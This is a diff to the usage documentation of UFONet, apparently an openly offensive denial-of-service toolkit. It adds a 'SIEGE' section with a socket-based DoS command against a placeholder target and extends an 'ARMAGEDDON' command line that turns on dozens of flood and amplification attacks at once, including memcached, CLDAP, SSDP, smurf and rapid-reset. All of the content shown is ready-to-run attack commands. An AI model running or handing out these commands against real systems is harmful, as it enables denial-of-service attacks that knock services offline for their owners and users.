@@ -134,8 +134,14 @@
  ufonet -a "http://target.com" -r "100" --threads "100" --pipeline "1000" --loic "1000" --goldeneye "1000"
 
 ----------------------------------------------
++_SIEGE (socket-based DoS, duration-bounded) (non-root):
+----------------------------------------------
+
+ ufonet -m "target.com" --telnetiac "60" --ultraudp "60" --dukenuke "60"
+
+----------------------------------------------
 +_ARMAGEDDON! (with ALL!) (as root):
 ----------------------------------------------
 
- ufonet -a http://target.com -r "100" --threads "100" --loic "1000" --loris "1000" --slowread "1000" --goldeneye "1000" --rapidreset "1000" --ufosyn "1000" --spray "1000" --smurf "1000" --xmas "1000" --nuke "1000" --tachyon "1000" --monlist "1000" --fraggle "1000" --sniper "1000" --ufoack "1000" --uforst "1000" --finflood "1000" --droper "1000" --overlap "1000" --pinger "1000" --ufoudp "1000" --memcached "1000" --chargen "1000" --cldap "1000" --ssdp "1000" --qotd "1000" --tftp "1000" --wsdisco "1000" --coap "1000" --mssql "1000" --arms "1000" --plex "1000" --netbios "1000" --ripv1 "1000" --middlebox "1000" --sackpanic "1000" --getbulk "1000" --rudy "1000" --pipeline "1000"
+ ufonet -a http://target.com -r "100" --threads "100" --loic "1000" --loris "1000" --slowread "1000" --goldeneye "1000" --rapidreset "1000" --ufosyn "1000" --spray "1000" --smurf "1000" --xmas "1000" --nuke "1000" --tachyon "1000" --monlist "1000" --fraggle "1000" --sniper "1000" --ufoack "1000" --uforst "1000" --finflood "1000" --droper "1000" --overlap "1000" --pinger "1000" --ufoudp "1000" --memcached "1000" --chargen "1000" --cldap "1000" --ssdp "1000" --qotd "1000" --tftp "1000" --wsdisco "1000" --coap "1000" --mssql "1000" --arms "1000" --plex "1000" --netbios "1000" --ripv1 "1000" --middlebox "1000" --sackpanic "1000" --getbulk "1000" --rudy "1000" --pipeline "1000" --telnetiac "60" --ultraudp "60" --dukenuke "60"
 
